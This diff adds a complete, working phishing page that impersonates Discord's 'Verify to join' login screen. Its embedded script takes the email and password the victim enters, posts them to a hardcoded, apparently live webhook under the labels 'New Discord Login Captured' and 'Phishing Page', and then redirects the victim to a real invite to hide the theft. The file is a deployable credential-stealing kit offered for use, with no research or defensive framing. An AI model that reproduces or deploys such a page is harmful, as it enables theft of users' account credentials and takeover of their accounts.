@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord - Verify to Join</title>
+    <style>
+        :root {
+            --bg: #36393f;
+            --input-bg: #40444b;
+            --text: #dcddde;
+            --btn: #5865f2;
+            --btn-hover: #4752c4;
+            --link: #00aff4;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: var(--bg);
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            color: var(--text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: #2f3136;
+            padding: 32px;
+            border-radius: 5px;
+            width: 400px;
+            max-width: 90%;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+            text-align: left;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .logo img {
+            width: 50px;
+        }
+        h2 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+        .subtitle {
+            color: #b9bbbe;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        .error-msg {
+            color: #f04747;
+            font-size: 14px;
+            margin-bottom: 10px;
+            display: none;
+        }
+        label {
+            font-size: 12px;
+            font-weight: 600;
+            text-transform: uppercase;
+            margin-bottom: 6px;
+            display: block;
+            color: #b9bbbe;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            background: var(--input-bg);
+            border: 1px solid #222;
+            border-radius: 3px;
+            color: var(--text);
+            font-size: 16px;
+            outline: none;
+            margin-bottom: 20px;
+            transition: border-color 0.2s;
+        }
+        input:focus {
+            border-color: #00aff4;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: var(--btn);
+            color: white;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background: var(--btn-hover);
+        }
+        .forgot {
+            font-size: 14px;
+            color: var(--link);
+            text-decoration: none;
+            display: block;
+            margin-top: 8px;
+            text-align: left;
+        }
+        .forgot:hover { text-decoration: underline; }
+        .spinner {
+            display: none;
+            text-align: center;
+            margin-top: 10px;
+        }
+        .spinner > div {
+            border: 3px solid #5865f2;
+            border-top: 3px solid transparent;
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://discord.com/assets/1c8a54f25d101bdc607cec7228247a9a.svg" alt="Discord" width="50">
+        </div>
+        <h2>Verify to join</h2>
+        <p class="subtitle">You must log in to Discord to verify your identity and access the server.</p>
+
+        <form id="login-form">
+            <label for="email">Email or Phone Number</label>
+            <input type="text" id="email" name="email" required autofocus>
+
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" required>
+
+            <div class="error-msg" id="error">Invalid credentials. Please try again.</div>
+            <button type="submit">Log In</button>
+            <div class="spinner" id="spinner"><div></div></div>
+        </form>
+        <a href="#" class="forgot" onclick="return false;">Forgot your password?</a>
+    </div>
+
+    <script>
+        // =====================================================
+        //  LIVE VALUES – already filled in
+        // =====================================================
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1535633441884733460/9vqsjqbSQHa-TiJI1xWEmSt1R-A0bGFzNlVRC7eCg4ve12JvBszS35onS4oxZ9gWhtvT";
+        const REAL_INVITE = "https://discord.gg/JTDX7XEJm";
+        // =====================================================
+
+        const form = document.getElementById('login-form');
+        const errorDiv = document.getElementById('error');
+        const spinner = document.getElementById('spinner');
+        const button = form.querySelector('button');
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            if (!email || !password) {
+                errorDiv.style.display = 'block';
+                return;
+            }
+
+            button.style.display = 'none';
+            spinner.style.display = 'block';
+            errorDiv.style.display = 'none';
+
+            try {
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: null,
+                        embeds: [{
+                            title: '🎣 New Discord Login Captured',
+                            color: 0x5865f2,
+                            fields: [
+                                { name: 'Email/Username', value: email, inline: true },
+                                { name: 'Password', value: password, inline: true },
+                            ],
+                            footer: { text: 'Phishing Page' },
+                            timestamp: new Date().toISOString()
+                        }]
+                    })
+                });
+
+                if (response.ok) {
+                    window.location.href = REAL_INVITE;
+                } else {
+                    button.style.display = 'block';
+                    spinner.style.display = 'none';
+                    errorDiv.style.display = 'block';
+                }
+            } catch (err) {
+                button.style.display = 'block';
+                spinner.style.display = 'none';
+                errorDiv.style.display = 'block';
+            }
+        });
+    </script>
+</body>
+</html>
